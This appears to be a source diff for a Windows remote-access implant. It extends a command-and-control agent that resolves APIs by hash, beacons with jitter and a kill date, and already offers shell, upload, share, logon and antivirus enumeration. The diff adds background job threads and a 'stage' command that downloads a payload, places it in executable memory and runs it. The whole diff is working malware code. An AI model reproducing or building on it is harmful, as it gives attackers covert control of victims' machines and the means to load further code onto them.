@@ -2,15 +2,35 @@
 #include "Package.h"
 #include "Resolve.h"
 #include "Hashes.h"
+#include "Transport.h"
 #include <stdio.h>
 #include <stdarg.h>
 #include <tlhelp32.h>
 
 extern UINT32   g_AgentID;
 extern DWORD    g_SleepTime;
+extern DWORD    g_Jitter;
 extern BOOL     g_Connected;
 
-#define COMMAND_COUNT 12
+#define COMMAND_COUNT 16
+#define MAX_JOBS 16
+
+typedef struct _JOB_PARAM {
+    FnCommandHandler Function;
+    PVOID            Data;
+    UINT32           Length;
+    UINT32           Endian;
+    int              Slot;
+} JOB_PARAM;
+
+typedef struct _JOB_ENTRY {
+    DWORD  ID;
+    HANDLE Thread;
+    LONG   Active;
+} JOB_ENTRY;
+
+static JOB_ENTRY g_Jobs[MAX_JOBS];
+static DWORD     g_NextJob = 1;
 
 VOID TaskParserNew(PTASK_PARSER Parser, PVOID Buffer, UINT32 Size, UINT32 Endian){
     Parser->Buffer = (PUCHAR)Buffer;
@@ -1030,6 +1050,90 @@ VOID CommandAvEnum(PTASK_PARSER Parser){
     PackageTransmit(pkg, NULL, NULL);
 }
 
+static DWORD WINAPI JobThread(LPVOID lpParam){
+    JOB_PARAM *p = (JOB_PARAM*)lpParam;
+    TASK_PARSER parser = { 0 };
+    TaskParserNew(&parser, p->Data, p->Length, p->Endian);
+    p->Function(&parser);
+    if (p->Data){
+        memset(p->Data, 0, p->Length);
+        LocalFree(p->Data);
+    }
+    int slot = p->Slot;
+    LocalFree(p);
+    InterlockedExchange(&g_Jobs[slot].Active, 0);
+    return 0;
+}
+
+static BOOL StartJob(FnCommandHandler Function, PTASK_PARSER Parser){
+    typedef HANDLE (WINAPI* fn_CreateThread)(LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
+    typedef HLOCAL (WINAPI* fn_Alloc)(UINT, SIZE_T);
+    typedef HLOCAL (WINAPI* fn_Free)(HLOCAL);
+    typedef BOOL (WINAPI* fn_Close)(HANDLE);
+
+    if (!Function || !Parser)
+        return FALSE;
+
+    int slot = -1;
+    for (int i = 0; i < MAX_JOBS; i++){
+        if (InterlockedCompareExchange(&g_Jobs[i].Active, 0, 0) == 0){
+            slot = i;
+            break;
+        }
+    }
+    if (slot < 0)
+        return FALSE;
+
+    HMODULE k32 = ResolveModuleH(H_KERNEL32);
+    if (!k32)
+        return FALSE;
+
+    fn_CreateThread pCreate = (fn_CreateThread)ResolveFuncH(k32, H_CreateThread);
+    fn_Alloc pAlloc = (fn_Alloc)ResolveFuncH(k32, H_LocalAlloc);
+    fn_Free pFree = (fn_Free)ResolveFuncH(k32, H_LocalFree);
+    fn_Close pClose = (fn_Close)ResolveFuncH(k32, H_CloseHandle);
+    if (!pCreate || !pAlloc || !pFree)
+        return FALSE;
+
+    JOB_PARAM *param = (JOB_PARAM*)pAlloc(LPTR, sizeof(JOB_PARAM));
+    if (!param)
+        return FALSE;
+
+    PVOID data = NULL;
+    if (Parser->Length){
+        data = pAlloc(LPTR, Parser->Length);
+        if (!data){
+            pFree(param);
+            return FALSE;
+        }
+        memcpy(data, Parser->Buffer, Parser->Length);
+    }
+
+    param->Function = Function;
+    param->Data = data;
+    param->Length = Parser->Length;
+    param->Endian = Parser->Endian;
+    param->Slot = slot;
+
+    if (g_Jobs[slot].Thread && pClose)
+        pClose(g_Jobs[slot].Thread);
+    g_Jobs[slot].Thread = NULL;
+    g_Jobs[slot].ID = g_NextJob++;
+    if (g_NextJob == 0)
+        g_NextJob = 1;
+    InterlockedExchange(&g_Jobs[slot].Active, 1);
+
+    HANDLE h = pCreate(NULL, 0, JobThread, param, 0, NULL);
+    if (!h){
+        InterlockedExchange(&g_Jobs[slot].Active, 0);
+        if (data) pFree(data);
+        pFree(param);
+        return FALSE;
+    }
+    g_Jobs[slot].Thread = h;
+    return TRUE;
+}
+
 static COMMAND_ENTRY CommandTable[COMMAND_COUNT] = {
     { .ID = COMMAND_SHELL,    .Function = CommandShell },
     { .ID = COMMAND_UPLOAD,   .Function = CommandUpload },
@@ -1043,16 +1147,22 @@ static COMMAND_ENTRY CommandTable[COMMAND_COUNT] = {
     { .ID = COMMAND_SHARES,     .Function = CommandShares },
     { .ID = COMMAND_LOGONS,     .Function = CommandLogons },
     { .ID = COMMAND_AVENUM,     .Function = CommandAvEnum },
+    { .ID = COMMAND_SLEEP,      .Function = CommandSleep },
+    { .ID = COMMAND_JOBLIST,    .Function = CommandJobList },
+    { .ID = COMMAND_JOBKILL,    .Function = CommandJobKill },
+    { .ID = COMMAND_STAGE,      .Function = CommandStage },
 };
 
 VOID CommandDispatcher(VOID){
     typedef VOID (WINAPI* fn_Sleep)(DWORD);
+    typedef DWORD (WINAPI* fn_Tick)(VOID);
     typedef HLOCAL (WINAPI* fn_Free)(HLOCAL);
 
     HMODULE k32 = ResolveModuleH(H_KERNEL32);
     if (!k32) return;
 
     fn_Sleep pSleep = (fn_Sleep)ResolveFuncH(k32, H_Sleep);
+    fn_Tick  pTick  = (fn_Tick)ResolveFuncH(k32, H_GetTickCount);
     fn_Free  pFree  = (fn_Free)ResolveFuncH(k32, H_LocalFree);
     if (!pSleep || !pFree) return;
 
@@ -1063,8 +1173,15 @@ VOID CommandDispatcher(VOID){
     do {
         if (!g_Connected)
             return;
+        if (!BeaconAllowed() || KillDatePassed()){
+            g_Connected = FALSE;
+            return;
+        }
 
-        pSleep(g_SleepTime * 1000);
+        DWORD delay = g_SleepTime * 1000;
+        if (g_Jitter && pTick)
+            delay += (DWORD)((ULONGLONG)delay * (pTick() % (g_Jitter + 1)) / 100);
+        pSleep(delay);
 
         Package = PackageCreate(COMMAND_GET_JOB);
         PackageAddInt32(Package, g_AgentID);
@@ -1098,7 +1215,10 @@ VOID CommandDispatcher(VOID){
                 BOOL found = FALSE;
                 for (UINT32 i = 0; i < COMMAND_COUNT; i++){
                     if (CommandTable[i].ID == cmd){
-                        CommandTable[i].Function(&Task);
+                        if (cmd == COMMAND_SLEEP || cmd == COMMAND_JOBLIST || cmd == COMMAND_JOBKILL)
+                            CommandTable[i].Function(&Task);
+                        else if (!StartJob(CommandTable[i].Function, &Task))
+                            SendText("job start failed");
                         found = TRUE;
                         break;
                     }
@@ -1117,4 +1237,147 @@ VOID CommandDispatcher(VOID){
     } while (TRUE);
 
     g_Connected = FALSE;
+}
+
+VOID CommandSleep(PTASK_PARSER Parser){
+    INT32 delay = (INT32)TaskParserGetInt32(Parser);
+    INT32 jitter = (INT32)TaskParserGetInt32(Parser);
+    if (delay >= 0 && delay <= 86400)
+        g_SleepTime = (DWORD)delay;
+    if (jitter >= 0 && jitter <= 100)
+        g_Jitter = (DWORD)jitter;
+
+    char msg[128];
+    int n = wsprintfA(msg, "sleep %lu jitter %lu%%", g_SleepTime, g_Jitter);
+    PPACKAGE pkg = PackageCreate(COMMAND_OUTPUT);
+    PackageAddBytes(pkg, (PUCHAR)msg, n);
+    PackageTransmit(pkg, NULL, NULL);
+}
+
+VOID CommandJobList(PTASK_PARSER Parser){
+    CHAR out[2048];
+    int pos = 0;
+    int count = 0;
+
+    for (int i = 0; i < MAX_JOBS; i++){
+        if (InterlockedCompareExchange(&g_Jobs[i].Active, 0, 0) == 0)
+            continue;
+        pos = Append(out, (int)sizeof(out), pos, "%lu  running\n", g_Jobs[i].ID);
+        count++;
+    }
+
+    if (!count)
+        pos = Append(out, (int)sizeof(out), pos, "no jobs\n");
+
+    PPACKAGE pkg = PackageCreate(COMMAND_OUTPUT);
+    PackageAddBytes(pkg, (PUCHAR)out, pos);
+    PackageTransmit(pkg, NULL, NULL);
+}
+
+VOID CommandJobKill(PTASK_PARSER Parser){
+    typedef BOOL (WINAPI* fn_TerminateThread)(HANDLE, DWORD);
+    typedef BOOL (WINAPI* fn_Close)(HANDLE);
+
+    DWORD id = TaskParserGetInt32(Parser);
+    BOOL killed = FALSE;
+
+    HMODULE k32 = ResolveModuleH(H_KERNEL32);
+    if (!k32)
+        return;
+
+    fn_TerminateThread pTerm = (fn_TerminateThread)ResolveFuncH(k32, H_TerminateThread);
+    fn_Close pClose = (fn_Close)ResolveFuncH(k32, H_CloseHandle);
+
+    for (int i = 0; i < MAX_JOBS; i++){
+        if (InterlockedCompareExchange(&g_Jobs[i].Active, 0, 0) == 0)
+            continue;
+        if (g_Jobs[i].ID != id)
+            continue;
+        if (pTerm && g_Jobs[i].Thread)
+            pTerm(g_Jobs[i].Thread, 0);
+        InterlockedExchange(&g_Jobs[i].Active, 0);
+        if (pClose && g_Jobs[i].Thread)
+            pClose(g_Jobs[i].Thread);
+        g_Jobs[i].Thread = NULL;
+        killed = TRUE;
+        break;
+    }
+
+    char msg[128];
+    int n = wsprintfA(msg, "job %lu %s", id, killed ? "killed" : "not found");
+    PPACKAGE pkg = PackageCreate(COMMAND_OUTPUT);
+    PackageAddBytes(pkg, (PUCHAR)msg, n);
+    PackageTransmit(pkg, NULL, NULL);
+}
+
+VOID CommandStage(PTASK_PARSER Parser){
+    typedef LPVOID (WINAPI* fn_Alloc)(LPVOID, SIZE_T, DWORD, DWORD);
+    typedef HANDLE (WINAPI* fn_CreateThread)(LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
+    typedef BOOL (WINAPI* fn_Close)(HANDLE);
+
+    UINT32 pathLen = 0;
+    PCHAR path = TaskParserGetBytes(Parser, &pathLen);
+    if (!path || pathLen == 0){
+        SendText("stage: bad args");
+        return;
+    }
+
+    WCHAR wpath[256];
+    int n = 0;
+    while (n < 255 && (UINT32)n < pathLen && path[n]){
+        wpath[n] = (WCHAR)(UCHAR)path[n];
+        n++;
+    }
+    wpath[n] = 0;
+    if (n == 0){
+        SendText("stage: bad path");
+        return;
+    }
+
+    DWORD len = 0;
+    PUCHAR buf = FetchPayload(wpath, &len);
+    if (!buf || len == 0){
+        if (buf) LocalFree(buf);
+        SendText("stage: fetch failed");
+        return;
+    }
+
+    HMODULE k32 = ResolveModuleH(H_KERNEL32);
+    if (!k32){
+        LocalFree(buf);
+        SendText("stage: no kernel32");
+        return;
+    }
+
+    fn_Alloc pAlloc = (fn_Alloc)ResolveFuncH(k32, H_VirtualAlloc);
+    fn_CreateThread pCreate = (fn_CreateThread)ResolveFuncH(k32, H_CreateThread);
+    fn_Close pClose = (fn_Close)ResolveFuncH(k32, H_CloseHandle);
+    if (!pAlloc || !pCreate){
+        LocalFree(buf);
+        SendText("stage: resolve failed");
+        return;
+    }
+
+    PVOID mem = pAlloc(NULL, len, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (!mem){
+        LocalFree(buf);
+        SendText("stage: alloc failed");
+        return;
+    }
+
+    memcpy(mem, buf, len);
+    LocalFree(buf);
+
+    HANDLE h = pCreate(NULL, 0, (LPTHREAD_START_ROUTINE)mem, NULL, 0, NULL);
+    if (!h){
+        SendText("stage: thread failed");
+        return;
+    }
+    if (pClose) pClose(h);
+
+    char msg[128];
+    int m = wsprintfA(msg, "staged %lu bytes", len);
+    PPACKAGE pkg = PackageCreate(COMMAND_OUTPUT);
+    PackageAddBytes(pkg, (PUCHAR)msg, m);
+    PackageTransmit(pkg, NULL, NULL);
 }
